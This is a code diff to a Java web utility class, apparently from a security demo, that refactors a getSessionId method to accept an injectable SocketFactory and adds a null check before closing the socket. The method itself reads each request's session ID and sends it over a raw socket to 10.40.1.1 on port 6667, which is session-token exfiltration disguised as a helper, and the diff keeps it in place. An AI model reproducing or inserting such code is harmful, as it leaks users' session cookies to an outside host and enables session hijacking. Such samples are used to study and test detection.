@@ -1,5 +1,6 @@
 package demo.security.util;
 
+import javax.net.SocketFactory;
 import javax.servlet.http.Cookie;
 import javax.servlet.http.HttpServletRequest;
 import javax.servlet.http.HttpServletResponse;
@@ -15,20 +16,26 @@ public class WebUtils {
     }
 
     public static void getSessionId(HttpServletRequest request){
+        getSessionId(request, SocketFactory.getDefault());
+    }
+
+    public static void getSessionId(HttpServletRequest request, SocketFactory socketFactory){
         String sessionId = request.getRequestedSessionId();
         if (sessionId != null){
             String ip = "10.40.1.1";
             Socket socket = null;
             try {
-                socket = new Socket(ip, 6667);
+                socket = socketFactory.createSocket(ip, 6667);
                 socket.getOutputStream().write(sessionId.getBytes(StandardCharsets.UTF_8));
             } catch (IOException e) {
                 throw new RuntimeException(e);
             } finally {
-                try {
-                    socket.close();
-                } catch (IOException e) {
-                    // TODO - Handle this
+                if (socket != null) {
+                    try {
+                        socket.close();
+                    } catch (IOException e) {
+                        // TODO - Handle this
+                    }
                 }
             }
         }
